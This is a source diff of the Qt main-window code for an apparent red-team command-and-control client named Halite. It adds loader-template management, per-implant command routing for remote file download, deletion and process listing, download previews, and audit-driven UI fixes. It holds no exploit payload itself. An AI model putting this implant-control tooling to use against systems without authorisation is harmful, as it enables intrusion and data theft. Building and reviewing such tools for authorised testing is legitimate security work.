@@ -1,14 +1,17 @@
 #include "mainwindow.h"
 #include "palette.h"
+#include "serverurl.h"
 #include "uicommon.h"
 #include "uifmt.h"
 #include "windowframe.h"
 
 #include "filesbrowser.h"
 #include "downloadsviewer.h"
+#include "docsviewer.h"
 #include "graphview.h"
 #include "hostingdialog.h"
 #include "listenerdialog.h"
+#include "loadereditor.h"
 #include "payloadgenerator.h"
 #include "processtree.h"
 #include "screenshotsviewer.h"
@@ -16,8 +19,11 @@
 #include <QApplication>
 #include <QAction>
 #include <QClipboard>
+#include <QCloseEvent>
 #include <QColor>
 #include <QComboBox>
+#include <QInputDialog>
+#include <QCryptographicHash>
 #include <QDateTime>
 #include <QDialog>
 #include <QDialogButtonBox>
@@ -57,10 +63,13 @@
 #include <QTableWidget>
 #include <QTableWidgetItem>
 #include <QTimer>
+#include <QUrlQuery>
 #include <QVariant>
 #include <QToolButton>
 #include <QVBoxLayout>
 #include <QWidget>
+
+#include <algorithm>
 
 MainWindow::MainWindow(QWidget *parent)
     : QMainWindow(parent)
@@ -131,6 +140,10 @@ MainWindow::MainWindow(QWidget *parent)
     connect(m_downloadPayloadButton, &QPushButton::clicked, this,
             &MainWindow::downloadPayload);
     connect(m_deletePayloadButton, &QPushButton::clicked, this, &MainWindow::deletePayload);
+    connect(m_refreshLoadersButton, &QPushButton::clicked, this, &MainWindow::refreshLoaders);
+    connect(m_addLoaderButton, &QPushButton::clicked, this, &MainWindow::addLoader);
+    connect(m_editLoaderButton, &QPushButton::clicked, this, &MainWindow::editLoader);
+    connect(m_deleteLoaderButton, &QPushButton::clicked, this, &MainWindow::deleteLoader);
     connect(m_refreshBofsButton, &QPushButton::clicked, this, &MainWindow::refreshBofs);
     connect(m_uploadBofButton, &QPushButton::clicked, this, &MainWindow::uploadBof);
     connect(m_refreshDotnetsButton, &QPushButton::clicked, this,
@@ -171,45 +184,88 @@ MainWindow::MainWindow(QWidget *parent)
     connect(&m_api, &ApiClient::agentsReceived, this, &MainWindow::onAgentsReceived);
     connect(&m_api, &ApiClient::agentReceived, this, &MainWindow::onAgentDetail);
     connect(&m_api, &ApiClient::sessionReceived, this, &MainWindow::onAgentSession);
+    // A failed session fetch must not lock rehydration out: the next
+    // selection retries (audit §3.1 — the old code marked the agent
+    // rehydrated before the request even succeeded).
+    connect(&m_api, &ApiClient::sessionFailed, this, [this](const QString &agentId) {
+        m_rehydrated.remove(agentId);
+    });
     connect(&m_api, &ApiClient::apiError, this, &MainWindow::onApiError);
     connect(&m_api, &ApiClient::taskCreated, this, [this](const QJsonObject &task) {
-        // Console-dispatched commands are echoed as they are typed; skip the
-        // generic line for them.
+        // Console-dispatched commands are echoed as they are typed; skip
+        // the generic line for them.
+        const qint64 taskId = jsonId(task.value(QStringLiteral("id")));
+        const QString taskAgent = task.value(QStringLiteral("agent_id")).toString();
+        const QString taskType = task.value(QStringLiteral("type")).toString();
         if (!matchConsoleDispatch(task, false)) {
-            appendAgentLog(task.value(QStringLiteral("agent_id")).toString(),
+            appendAgentLog(taskAgent,
                           QStringLiteral("task %1 (%2) created")
-                              .arg(QString::number(task.value(QStringLiteral("id")).toDouble(),
-                                                    'f', 0))
-                              .arg(task.value(QStringLiteral("type")).toString()),
+                              .arg(QString::number(taskId))
+                              .arg(taskType),
                           kLogDebug);
         }
-        if (task.value(QStringLiteral("agent_id")).toString() == m_selectedAgentId) {
+        // Files-tab listings correlate by task id from here on (audit
+        // §6.12): the enum_dir fetch this creation answers is registered
+        // with the owning implant's tree.
+        if (taskType == QLatin1String("enum_dir")) {
+            const QString path =
+                task.value(QStringLiteral("args")).toObject()
+                    .value(QStringLiteral("path"))
+                    .toString();
+            m_filesBrowser->noteEnumDirTask(taskAgent, taskId, path);
+        }
+        if (taskAgent == m_selectedAgentId) {
             scheduleTaskRefresh();
         }
     });
+    // A failed task creation rolls the pending console-dispatch entry
+    // back (audit §2.2): without it, a later IDENTICAL task from anyone
+    // would consume the dead entry's slot and render as if it were ours.
+    connect(&m_api, &ApiClient::taskCreateFailed, this,
+            [this](const QString &agentId, const QString &type,
+                   const QJsonObject &args) {
+                // Exact match first (agent + type + args, newest first);
+                // fall back to the newest un-identified entry for the
+                // agent when the args no longer compare (a loop body's
+                // tag can differ).
+                for (int i = m_consoleDispatches.size() - 1; i >= 0; --i) {
+                    const ConsoleDispatch &dispatch = m_consoleDispatches.at(i);
+                    if (dispatch.taskId == 0 && dispatch.agentId == agentId &&
+                        dispatch.type == type && dispatch.args == args) {
+                        m_consoleDispatches.removeAt(i);
+                        return;
+                    }
+                }
+                for (int i = m_consoleDispatches.size() - 1; i >= 0; --i) {
+                    const ConsoleDispatch &dispatch = m_consoleDispatches.at(i);
+                    if (dispatch.taskId == 0 && dispatch.agentId == agentId) {
+                        m_consoleDispatches.removeAt(i);
+                        return;
+                    }
+                }
+            });
     connect(&m_api, &ApiClient::loopCreated, this, [this](const QJsonObject &loop) {
         // `timeloop` creation confirmation. The first iteration is already
         // enqueued server-side; its own task events render beacon-style.
         const QString agentId = loop.value(QStringLiteral("agent_id")).toString();
         const QString summary =
             taskArgsSummary(loop.value(QStringLiteral("args")).toObject());
-        const double intervalSec = loop.value(QStringLiteral("interval_sec")).toDouble();
+        const qint64 intervalSec = jsonId(loop.value(QStringLiteral("interval_sec")));
         appendAgentLog(agentId,
                        QStringLiteral("timeloop #%1 started: %2 x%3 %4 — %5")
-                           .arg(QString::number(loop.value(QStringLiteral("id")).toDouble(),
-                                                'f', 0))
+                           .arg(QString::number(jsonId(loop.value(QStringLiteral("id")))))
                            .arg(loop.value(QStringLiteral("type")).toString())
-                           .arg(QString::number(loop.value(QStringLiteral("count")).toDouble(),
-                                                'f', 0))
+                           .arg(QString::number(jsonId(loop.value(QStringLiteral("count")))))
                            .arg(intervalSec > 0
                                     ? QStringLiteral("every %1s")
-                                          .arg(QString::number(intervalSec, 'f', 0))
+                                          .arg(QString::number(intervalSec))
                                     : QStringLiteral("(burst)"))
                            .arg(summary.isEmpty() ? QStringLiteral("(no args)")
                                                   : summary),
                        kLogDebug);
     });
-    connect(&m_api, &ApiClient::loopsReceived, this, [this](const QJsonArray &loops) {
+    connect(&m_api, &ApiClient::loopsReceived, this,
+            [this](const QString &agentId, const QJsonArray &loops) {
         // `timeloop list`: the fetch is agent-scoped, but the rows carry
         // their own agent_id, so they render into the right console
         // buffers either way (grouped: one buffered write per implant).
@@ -226,36 +282,37 @@ MainWindow::MainWindow(QWidget *parent)
             lastAgent = loopAgent;
             const QString summary =
                 taskArgsSummary(loop.value(QStringLiteral("args")).toObject());
-            const double intervalSec =
-                loop.value(QStringLiteral("interval_sec")).toDouble();
+            const qint64 intervalSec =
+                jsonId(loop.value(QStringLiteral("interval_sec")));
             text += QStringLiteral("#%1 %2  %3/%4  %5 %6  (%7)\n")
-                        .arg(QString::number(loop.value(QStringLiteral("id")).toDouble(),
-                                             'f', 0))
+                        .arg(QString::number(jsonId(loop.value(QStringLiteral("id")))))
                         .arg(loop.value(QStringLiteral("status")).toString())
-                        .arg(QString::number(loop.value(QStringLiteral("iteration")).toDouble(),
-                                             'f', 0))
-                        .arg(QString::number(loop.value(QStringLiteral("count")).toDouble(),
-                                             'f', 0))
+                        .arg(QString::number(jsonId(loop.value(QStringLiteral("iteration")))))
+                        .arg(QString::number(jsonId(loop.value(QStringLiteral("count")))))
                         .arg(loop.value(QStringLiteral("type")).toString())
                         .arg(summary)
                         .arg(intervalSec > 0
                                  ? QStringLiteral("every %1s")
-                                       .arg(QString::number(intervalSec, 'f', 0))
+                                       .arg(QString::number(intervalSec))
                                  : QStringLiteral("burst"));
         }
         if (!text.trimmed().isEmpty()) {
             appendAgentLog(lastAgent, text.trimmed());
         } else if (loops.isEmpty()) {
-            appendAgentLog(m_selectedAgentId, QStringLiteral("(no loops)"));
+            // The ORIGINATING agent's console, not whoever happens to be
+            // selected when the reply lands (audit §7.4).
+            appendAgentLog(agentId, QStringLiteral("(no loops)"));
         }
     });
-    connect(&m_api, &ApiClient::loopDeleted, this, [this](qint64 loopId) {
-        // `timeloop stop` confirmation. Iterations already enqueued are
-        // ordinary task rows by now and still run.
-        appendAgentLog(m_selectedAgentId,
+    connect(&m_api, &ApiClient::loopDeleted, this,
+            [this](qint64 loopId, const QString &agentId) {
+        // `timeloop stop` confirmation, in the console of the implant
+        // the loop belonged to (audit §7.4). Iterations already enqueued
+        // are ordinary task rows by now and still run.
+        appendAgentLog(agentId,
                        QStringLiteral("timeloop #%1 stopped "
                                       "(queued iterations still run)")
-                           .arg(QString::number(loopId, 'f', 0)));
+                           .arg(QString::number(loopId)));
     });
     connect(&m_api, &ApiClient::taskDetailReceived, this,
             [this](const QJsonObject &task, const QJsonValue &result) {
@@ -271,7 +328,17 @@ MainWindow::MainWindow(QWidget *parent)
             [this](const QString &agentId, const QJsonArray &shots) {
                 // Per-agent: the gallery caches under the owning implant
                 // and only rebuilds the view when it is the one on screen.
-                m_screenshotsViewer->setShots(agentId, shots);
+                const int skipped = m_screenshotsViewer->setShots(agentId, shots);
+                if (skipped > 0) {
+                    // Decode failures used to be silent data loss (audit
+                    // §5.1): say how many captures would not decode.
+                    appendAgentLog(
+                        agentId,
+                        QStringLiteral("screenshot gallery: %1 capture(s) "
+                                        "did not decode")
+                            .arg(skipped),
+                        kLogDebug);
+                }
             });
     connect(&m_api, &ApiClient::downloadsReceived, this,
             [this](const QString &agentId, const QJsonArray &downloads) {
@@ -279,6 +346,17 @@ MainWindow::MainWindow(QWidget *parent)
                 // caches under the owning implant and only rebuilds the
                 // view when it is the one on screen.
                 m_downloadsViewer->setDownloads(agentId, downloads);
+            });
+    // Raw download bytes feed the Downloads tab's preview pane and its
+    // optional TXT content search. The id routes each result back; stale
+    // preview/search requests are dropped by the viewer's own state.
+    connect(&m_api, &ApiClient::downloadBytesReceived, this,
+            [this](qint64 downloadId, const QByteArray &bytes) {
+                m_downloadsViewer->setDownloadBytes(downloadId, bytes);
+            });
+    connect(&m_api, &ApiClient::downloadBytesFailed, this,
+            [this](qint64 downloadId, const QString &message) {
+                m_downloadsViewer->setDownloadBytesFailed(downloadId, message);
             });
     connect(&m_api, &ApiClient::fileSaved, this, [this](const QString &path) {
         notifySavedFile(path, QStringLiteral("saved %1").arg(path));
@@ -298,10 +376,26 @@ MainWindow::MainWindow(QWidget *parent)
         cleanupAgentDeletion(agentId);
     });
     connect(&m_api, &ApiClient::listenersReceived, this, &MainWindow::onListenersReceived);
+    connect(&m_api, &ApiClient::bindAddressesReceived, this, &MainWindow::onBindAddressesReceived);
     connect(&m_api, &ApiClient::listenerCreated, this, [this](const QJsonObject &listener) {
         appendConsole(QStringLiteral("listener created: %1 (%2)")
                           .arg(listener.value(QStringLiteral("name")).toString(),
                                listener.value(QStringLiteral("id")).toString()));
+        // Creation-time "enabled" safety net (audit §6.13): the server's
+        // create path honours the field (the row lands UNBOUND when
+        // disabled), so this disabling PATCH is normally a no-op — it
+        // covers an older server that lands the row enabled anyway.
+        if (m_pendingListenerDisabled &&
+            listener.value(QStringLiteral("enabled")).toBool()) {
+            m_pendingListenerDisabled = false;
+            const QString id = listener.value(QStringLiteral("id")).toString();
+            if (!id.isEmpty()) {
+                QJsonObject disable;
+                disable.insert(QStringLiteral("enabled"), false);
+                m_api.patchListener(id, disable);
+            }
+        }
+        m_pendingListenerDisabled = false;
         scheduleListenerRefresh();
     });
     connect(&m_api, &ApiClient::listenerUpdated, this, [this](const QJsonObject &listener) {
@@ -322,46 +416,71 @@ MainWindow::MainWindow(QWidget *parent)
                 appendConsole(
                     QStringLiteral("payload %1 building — the agent record appears "
                                    "when an implant first checks in with it")
-                        .arg(QString::number(payload.value(QStringLiteral("id")).toDouble(),
-                                              'f', 0)));
+                        .arg(QString::number(jsonId(payload.value(QStringLiteral("id"))))));
                 schedulePayloadRefresh();
             });
     connect(&m_api, &ApiClient::payloadDeleted, this, [this](qint64 payloadId) {
         appendConsole(QStringLiteral("payload %1 deleted").arg(payloadId));
+        // Synchronous cleanup (audit §3.4): the cached row and any
+        // selection pointing at it go away NOW, so Edit/Download/Delete
+        // cannot keep operating on the deleted record until the refresh
+        // lands (or forever, if it fails).
+        cleanupArtifactRow(m_payloadsTable, m_payloads, payloadId);
         schedulePayloadRefresh();
     });
     connect(&m_api, &ApiClient::payloadDownloaded, this, [this](const QString &path) {
         notifySavedFile(path, QStringLiteral("payload saved to %1").arg(path));
     });
+    connect(&m_api, &ApiClient::loadersReceived, this, &MainWindow::onLoadersReceived);
+    connect(&m_api, &ApiClient::loaderVariablesReceived, this, &MainWindow::onLoaderVariablesReceived);
+    // The editor needs the template body, which the list endpoint does not
+    // carry: getLoader's reply opens the dialog directly.
+    connect(&m_api, &ApiClient::loaderReceived, this, [this](const QJsonObject &loader) {
+        LoaderEditorDialog dialog(m_loaderVariables,
+                                  loader.value(QStringLiteral("name")).toString(),
+                                  loader.value(QStringLiteral("kind")).toString(),
+                                  loader.value(QStringLiteral("body")).toString(), this);
+        if (dialog.exec() == QDialog::Accepted) {
+            m_api.updateLoader(jsonId(loader.value(QStringLiteral("id"))), dialog.fields());
+        }
+    });
+    connect(&m_api, &ApiClient::loaderSaved, this, [this](qint64) { refreshLoaders(); });
+    connect(&m_api, &ApiClient::loaderDeleted, this, [this](qint64) { refreshLoaders(); });
     connect(&m_api, &ApiClient::bofsReceived, this, &MainWindow::onBofsReceived);
     connect(&m_api, &ApiClient::bofInfoReceived, this, &MainWindow::onBofInfoReceived);
     connect(&m_api, &ApiClient::bofUploaded, this, [this](const QJsonObject &bof) {
+        const QString name = bof.value(QStringLiteral("name")).toString();
+        const QString serverSha = bof.value(QStringLiteral("sha256")).toString();
+        verifyUploadHash(QStringLiteral("bof"), name, serverSha);
         appendConsole(QStringLiteral("bof uploaded: %1 (%2 bytes, sha256 %3)")
-                          .arg(bof.value(QStringLiteral("name")).toString())
-                          .arg(QString::number(bof.value(QStringLiteral("size")).toDouble(),
-                                               'f', 0))
-                          .arg(bof.value(QStringLiteral("sha256")).toString()));
+                          .arg(name)
+                          .arg(QString::number(jsonId(bof.value(QStringLiteral("size")))))
+                          .arg(serverSha));
         scheduleBofRefresh();
     });
     connect(&m_api, &ApiClient::bofDeleted, this, [this](qint64 bofId) {
         appendConsole(QStringLiteral("bof %1 deleted").arg(bofId));
+        cleanupArtifactRow(m_bofsTable, m_bofs, bofId);
         scheduleBofRefresh();
     });
     connect(&m_api, &ApiClient::dotnetsReceived, this, &MainWindow::onDotnetsReceived);
     connect(&m_api, &ApiClient::dotnetInfoReceived, this, &MainWindow::onDotnetInfoReceived);
     connect(&m_api, &ApiClient::dotnetUploaded, this, [this](const QJsonObject &dotnet) {
         const QString version = dotnet.value(QStringLiteral("dotnet_version")).toString();
+        const QString name = dotnet.value(QStringLiteral("name")).toString();
+        const QString serverSha = dotnet.value(QStringLiteral("sha256")).toString();
+        verifyUploadHash(QStringLiteral("dotnet"), name, serverSha);
         appendConsole(QStringLiteral("dotnet uploaded: %1 (%2, %3 bytes, sha256 %4)")
-                          .arg(dotnet.value(QStringLiteral("name")).toString())
+                          .arg(name)
                           .arg(version.isEmpty() ? QStringLiteral("version N/A")
                                                  : QStringLiteral("version %1").arg(version))
-                          .arg(QString::number(dotnet.value(QStringLiteral("size")).toDouble(),
-                                               'f', 0))
-                          .arg(dotnet.value(QStringLiteral("sha256")).toString()));
+                          .arg(QString::number(jsonId(dotnet.value(QStringLiteral("size")))))
+                          .arg(serverSha));
         scheduleDotnetRefresh();
     });
     connect(&m_api, &ApiClient::dotnetDeleted, this, [this](qint64 dotnetId) {
         appendConsole(QStringLiteral("dotnet %1 deleted").arg(dotnetId));
+        cleanupArtifactRow(m_dotnetsTable, m_dotnets, dotnetId);
         scheduleDotnetRefresh();
     });
     connect(&m_api, &ApiClient::hostingReceived, this, &MainWindow::onHostingUpdated);
@@ -378,8 +497,27 @@ MainWindow::MainWindow(QWidget *parent)
                     QStringLiteral("system"), QStringLiteral("connection"),
                     QString(), text);
             });
-    connect(&m_ws, &WsClient::connectionChanged, this,
-            &MainWindow::updateConnectionState);
+    connect(&m_ws, &WsClient::connectionChanged, this, [this](bool connected) {
+        updateConnectionState(connected);
+        if (connected) {
+            m_hubWasConnected = true;
+            if (m_resyncPending) {
+                // The hub dropped and came back on its own: every
+                // current-state resource is re-fetched and the audit
+                // history re-seeded with dedup (audit §1.4 — the
+                // automatic reconnect used to only flip the label, so
+                // completions that landed during the outage never
+                // reached any viewer).
+                m_resyncPending = false;
+                resyncAfterReconnect();
+            }
+        } else if (m_hubWasConnected) {
+            // A real drop (not the red blip at the start of a connect
+            // attempt): the next hub-up must reconcile.
+            m_hubWasConnected = false;
+            m_resyncPending = true;
+        }
+    });
     connect(&m_ws, &WsClient::eventReceived, this, &MainWindow::onWsEvent);
 
     appendConsole(QStringLiteral("ready — the login dialog connects the client"));
@@ -450,6 +588,16 @@ void MainWindow::buildUi()
     // operator clicks another header their choice takes over the same way.
     m_agentsTable->horizontalHeader()->setSortIndicator(
         0, Qt::AscendingOrder);
+    // PID / Last seen / Sleep / Pending are plain display strings, and
+    // QTableWidget sorts by display TEXT — "100" before "20", "10s"
+    // before "9s" (audit §7.4). The numeric values ride Qt::UserRole+1
+    // (populateAgentsTable); once Qt's text sort lands, the numeric
+    // columns are re-sorted by their stored value.
+    connect(m_agentsTable->horizontalHeader(),
+            &QHeaderView::sortIndicatorChanged, this,
+            [this](int column, Qt::SortOrder order) {
+                resortAgentsColumn(column, order);
+            });
     // The counter column ticks every second; the date column is its
     // absolute counterpart. Tooltips say so where the operator looks.
     m_agentsTable->horizontalHeaderItem(5)->setToolTip(
@@ -507,7 +655,9 @@ void MainWindow::buildUi()
     eventLogButtons->addStretch(1);
     m_clearEventLogButton = new QPushButton(QStringLiteral("Clear"));
     m_clearEventLogButton->setToolTip(QStringLiteral(
-        "Drop every buffered event (history fetched from the server is gone too)"));
+        "Drop every buffered event.\n"
+        "The server's persisted history is re-fetched on the next "
+        "connect (File -> Connect), so cleared rows can come back."));
     connect(m_clearEventLogButton, &QPushButton::clicked, this,
             &MainWindow::clearEventLog);
     eventLogButtons->addWidget(m_clearEventLogButton);
@@ -518,7 +668,10 @@ void MainWindow::buildUi()
                                      QStringLiteral("Agent"),
                                      QStringLiteral("Details")});
     m_eventLogTable->setObjectName(QStringLiteral("eventLogTable"));
-    m_eventLogTable->setColumnWidth(0, 80);  // Time
+    // Time column: local HH:mm:ss, widened to carry the date when the
+    // event is not from today (audit §6.6 — a bare time-of-day makes
+    // multi-day audit output ambiguous).
+    m_eventLogTable->setColumnWidth(0, 110); // Time
     m_eventLogTable->setColumnWidth(1, 150); // Event
     m_eventLogTable->setColumnWidth(2, 220); // Agent
     eventLogLayout->addWidget(m_eventLogTable);
@@ -618,6 +771,31 @@ void MainWindow::buildUi()
     payloadsLayout->addWidget(m_payloadsTable);
 
     m_rightTabs->addTab(payloadsTab, QStringLiteral("Payloads"));
+
+    // ---- Loaders tab: stored, editable loader templates (docs/protocol.md
+    // "Loaders"). Templates are Crinja/Jinja text rendered around a bin
+    // payload at download/hosting time — not per-payload build records.
+    QWidget *loadersTab = nullptr;
+    auto *loadersLayout = beginTabPage(loadersTab);
+
+    auto *loaderButtons = new QHBoxLayout;
+    m_refreshLoadersButton = new QPushButton(QStringLiteral("Refresh"));
+    m_addLoaderButton = new QPushButton(QStringLiteral("New loader..."));
+    m_editLoaderButton = new QPushButton(QStringLiteral("Edit..."));
+    m_deleteLoaderButton = new QPushButton(QStringLiteral("Delete"));
+    loaderButtons->addWidget(m_refreshLoadersButton);
+    loaderButtons->addWidget(m_addLoaderButton);
+    loaderButtons->addWidget(m_editLoaderButton);
+    loaderButtons->addStretch(1);
+    loaderButtons->addWidget(m_deleteLoaderButton);
+    loadersLayout->addLayout(loaderButtons);
+
+    m_loadersTable = makeDataTable({QStringLiteral("ID"), QStringLiteral("Name"),
+                                    QStringLiteral("Kind"), QStringLiteral("Size"),
+                                    QStringLiteral("Created"), QStringLiteral("Updated")});
+    loadersLayout->addWidget(m_loadersTable);
+
+    m_rightTabs->addTab(loadersTab, QStringLiteral("Loaders"));
 
     // ---- BOFs tab: stored COFF objects (docs/protocol.md "BOFs"). Upload
     // here; right-click a row for Info / Delete / Run on implant. The
@@ -808,22 +986,33 @@ void MainWindow::buildUi()
             &MainWindow::onFetchDir);
     // File-list right-click actions route through the command bar's
     // machinery (echo + dispatch memory + beacon-style result rendering)
-    // on the implant the Files tab shows.
+    // on the implant the Files tab shows. The signal carries the OWNING
+    // agent id: the command targets that implant explicitly, so a
+    // selection change while the action is in flight cannot retarget it
+    // (audit §3.3). Delete is a destructive remote action and gets the
+    // same confirmation as every other delete (audit §6.1).
     connect(m_filesBrowser, &FilesBrowser::downloadFile, this,
-            [this](const QString &, const QString &path) {
-                runCommandLine(QStringLiteral("download %1").arg(path));
+            [this](const QString &agentId, const QString &path) {
+                runCommandLine(QStringLiteral("download %1").arg(path), agentId);
             });
     connect(m_filesBrowser, &FilesBrowser::deleteFile, this,
-            [this](const QString &, const QString &path) {
-                runCommandLine(QStringLiteral("del %1").arg(path));
+            [this](const QString &agentId, const QString &path) {
+                if (confirmDestructive(
+                        this, QStringLiteral("Delete remote file"),
+                        QStringLiteral("Delete %1 on implant %2? The file is "
+                                       "gone from the implant — this cannot be "
+                                       "undone.")
+                            .arg(path, agentId))) {
+                    runCommandLine(QStringLiteral("del %1").arg(path), agentId);
+                }
             });
     connect(m_filesBrowser, &FilesBrowser::catFile, this,
-            [this](const QString &, const QString &path) {
-                runCommandLine(QStringLiteral("cat %1").arg(path));
+            [this](const QString &agentId, const QString &path) {
+                runCommandLine(QStringLiteral("cat %1").arg(path), agentId);
             });
     connect(m_filesBrowser, &FilesBrowser::uploadFile, this,
-            [this](const QString &, const QString &remoteDir) {
-                onFilesUpload(remoteDir);
+            [this](const QString &agentId, const QString &remoteDir) {
+                onFilesUpload(remoteDir, agentId);
             });
 
     // Process hierarchy from the implant's ps output.
@@ -831,7 +1020,9 @@ void MainWindow::buildUi()
     m_processTree->setObjectName(QStringLiteral("processTree"));
     m_bottomTabs->addTab(m_processTree, QStringLiteral("Processes"));
     connect(m_processTree, &ProcessTree::refreshRequested, this, [this]() {
-        runCommandLine(QStringLiteral("ps"));
+        // The tree's own implant, not whatever is selected right now
+        // (audit §3.3).
+        runCommandLine(QStringLiteral("ps"), m_processTree->agentId());
     });
     // Right-click → "Inject" submenu on a process row: the tree emits the
     // technique + the row's pid; the dialog prefills the target.
@@ -874,15 +1065,53 @@ void MainWindow::buildUi()
             });
     connect(m_downloadsViewer, &DownloadsViewer::saveRequested, this,
             &MainWindow::saveDownload);
+    // Preview and TXT content search share the raw-bytes endpoint. The
+    // content-search flag keeps the two request families independent, so
+    // selecting a row does not cancel a background scan (and vice versa).
+    connect(m_downloadsViewer, &DownloadsViewer::previewRequested, this,
+            [this](qint64 downloadId, qint64 expectedSize,
+                   const QString &expectedSha256) {
+                m_api.fetchDownloadBytes(downloadId, expectedSize,
+                                         expectedSha256);
+            });
+    connect(m_downloadsViewer, &DownloadsViewer::contentSearchRequested, this,
+            [this](qint64 downloadId, qint64 expectedSize,
+                   const QString &expectedSha256) {
+                m_api.fetchDownloadBytes(downloadId, expectedSize,
+                                         expectedSha256, /*contentSearch=*/true);
+            });
+    connect(m_downloadsViewer, &DownloadsViewer::cancelContentSearchRequested,
+            this, [this] {
+                m_api.cancelDownloadFetches(QStringLiteral("download-search:"));
+            });
 
-    // Bottom strip tabs carry the same themed × button; the separator
-    // keeps the View menu grouped (main-strip toggles above, bottom below).
+    // Bottom strip tabs get the SAME treatment as the main strip (audit
+    // §6.8 — the tooltips and the README promise every tab can be dragged
+    // off or detached, but only the right bar had the handling): movable
+    // bar, drag-off-to-detach, right-click detach menu, themed × button.
+    // The separator keeps the View menu grouped (main-strip toggles above,
+    // bottom below).
     m_viewMenu->addSeparator();
+    m_bottomTabs->setMovable(true);
     for (int i = 0; i < m_bottomTabs->count(); ++i) {
         m_bottomTabOrder.append(m_bottomTabs->widget(i));
+        m_bottomTabs->setTabToolTip(
+            i, QStringLiteral("Drag along the bar to reorder. Drag away or right-click to detach."));
         registerTabToggle(m_bottomTabs->widget(i), m_bottomTabs->tabText(i),
                           m_bottomTabs->tabToolTip(i), /*bottom=*/true);
     }
+    connect(m_bottomTabs->tabBar(), &QTabBar::tabMoved, this, [this]() {
+        // Qt has updated the stack. Reorder only the docked slots so
+        // floating pages can return in any order without shifting each
+        // other (same rule as the main strip).
+        int index = 0;
+        for (QWidget *&page : m_bottomTabOrder) {
+            if (m_bottomTabs->indexOf(page) >= 0) {
+                page = m_bottomTabs->widget(index++);
+            }
+        }
+    });
+    m_bottomTabs->tabBar()->installEventFilter(this);
 
     consolePaneLayout->addWidget(m_bottomTabs);
 
@@ -995,6 +1224,26 @@ void MainWindow::buildMenuBar()
     // (registerTabToggle). Checked = docked in its strip; unchecking it (or
     // the tab's × button) hides it, re-checking re-docks it at its slot.
     m_viewMenu = bar->addMenu(QStringLiteral("&View"));
+
+    // Docs: the static documentation dialog — what Halite is and how it
+    // works (beacons, listeners, payloads, pivot beacons, ...). The
+    // second action jumps straight to the command bar's help table,
+    // rendered through the SAME shared text (commandReferenceText).
+    QMenu *docsMenu = bar->addMenu(QStringLiteral("&Docs"));
+    auto *howAction = docsMenu->addAction(
+        QStringLiteral("How Halite works..."));
+    howAction->setToolTip(QStringLiteral(
+        "What Halite is and how it works — beacons, listeners, "
+        "payloads, pivot beacons"));
+    connect(howAction, &QAction::triggered, this,
+            [this]() { showDocs(DocsDialog::kOverview); });
+    auto *commandsAction = docsMenu->addAction(
+        QStringLiteral("Command reference..."));
+    commandsAction->setToolTip(QStringLiteral(
+        "The command bar's full command table (the same text `help` "
+        "prints)"));
+    connect(commandsAction, &QAction::triggered, this,
+            [this]() { showDocs(DocsDialog::kCommandReference); });
 }
 
 void MainWindow::registerTabToggle(QWidget *page, const QString &title,
@@ -1088,6 +1337,13 @@ void MainWindow::hideTab(QWidget *page)
 // entry point for the quick actions: a viewer that was closed comes back.
 void MainWindow::showTab(QWidget *page)
 {
+    // A page still floating in its own window is re-docked by closing
+    // that window first (the Close handling runs the reattach callback,
+    // which re-inserts the page at its original slot) — the View menu
+    // must not re-dock "behind" the floating window and leave an empty
+    // top-level behind whose later close would re-dock a second time
+    // (audit §6.8).
+    closeDetachedWindowFor(page);
     for (const TabToggle &entry : m_tabToggles) {
         if (entry.page != page) {
             continue;
@@ -1158,6 +1414,11 @@ QWidget *MainWindow::spawnDetachedWindow(QWidget *pane, const QString &title,
 
     connect(dockButton, &QPushButton::clicked, win, [win]() { win->close(); });
     m_detachedPanes.insert(win, reattach);
+    // Reverse index (audit §6.8): a re-dock arriving through the View
+    // menu while the pane is still floating has to close THIS window —
+    // otherwise the re-dock leaves an empty floating window behind, and
+    // closing it later runs the reattach callback a second time.
+    m_detachedOwners.insert(pane, win);
     win->installEventFilter(this);
 
     win->resize(pane->size().expandedTo(QSize(560, 400)));
@@ -1165,17 +1426,55 @@ QWidget *MainWindow::spawnDetachedWindow(QWidget *pane, const QString &title,
     return win;
 }
 
-void MainWindow::handleTabMouse(QMouseEvent *mouse)
+// Closes the floating window hosting *page* (its re-dock callback runs
+// from the Close handling, then the empty window dies). No-op when the
+// page is docked.
+void MainWindow::closeDetachedWindowFor(QWidget *page)
+{
+    auto it = m_detachedOwners.find(page);
+    if (it == m_detachedOwners.end()) {
+        return;
+    }
+    QWidget *win = it.value();
+    m_detachedOwners.erase(it);
+    // The Close event's handler erases the m_detachedPanes entry and
+    // runs the re-dock; closing here re-docks the pane BEFORE the caller
+    // proceeds, so the View menu's re-dock lands on an already-docked
+    // page (the "select it" branch) instead of double-docking.
+    if (win) {
+        win->close();
+    }
+}
+
+void MainWindow::closeEvent(QCloseEvent *event)
+{
+    // File → Exit (and the window's own ×) must actually quit even with
+    // a detached pane floating: the parentless top-level window would
+    // otherwise keep the application alive (audit §6.8). Close every
+    // floating window first — each re-docks its pane, which is harmless
+    // on the way out.
+    const QList<QWidget *> windows = m_detachedPanes.keys();
+    for (QWidget *win : windows) {
+        if (win && win->isVisible()) {
+            win->close();
+        }
+    }
+    m_detachedPanes.clear();
+    m_detachedOwners.clear();
+    QMainWindow::closeEvent(event);
+}
+
+void MainWindow::handleTabMouse(QMouseEvent *mouse, QTabWidget *tabs)
 {
     if (mouse->button() != Qt::LeftButton) {
         return;
     }
 
-    auto *bar = m_rightTabs->tabBar();
+    auto *bar = tabs->tabBar();
     const QPoint pos = mouse->position().toPoint();
     if (mouse->type() == QEvent::MouseButtonPress) {
         // The index can change during a drag, so remember the page itself.
-        m_pressedTab = m_rightTabs->widget(bar->tabAt(pos));
+        m_pressedTab = tabs->widget(bar->tabAt(pos));
         return;
     }
 
@@ -1183,15 +1482,16 @@ void MainWindow::handleTabMouse(QMouseEvent *mouse)
     m_pressedTab = nullptr;
     // Allow a little vertical drift and horizontal drags past the last tab.
     const int margin = QApplication::startDragDistance();
-    const QRect strip(0, 0, m_rightTabs->width(), bar->height());
+    const QRect strip(0, 0, tabs->width(), bar->height());
     if (!page || strip.adjusted(-margin, -margin, margin, margin).contains(pos)) {
         return;
     }
 
     // Let QTabBar finish the drag before removing the tab.
     const QPoint drop = mouse->globalPosition().toPoint();
-    QTimer::singleShot(0, this, [this, page, drop]() {
-        auto *win = detachTabAt(m_rightTabs->indexOf(page));
+    const bool bottom = tabs == m_bottomTabs;
+    QTimer::singleShot(0, this, [this, page, drop, bottom, tabs]() {
+        auto *win = detachTabAt(tabs->indexOf(page), bottom);
         auto *screen = QApplication::screenAt(drop);
         if (!win || !screen) {
             return;
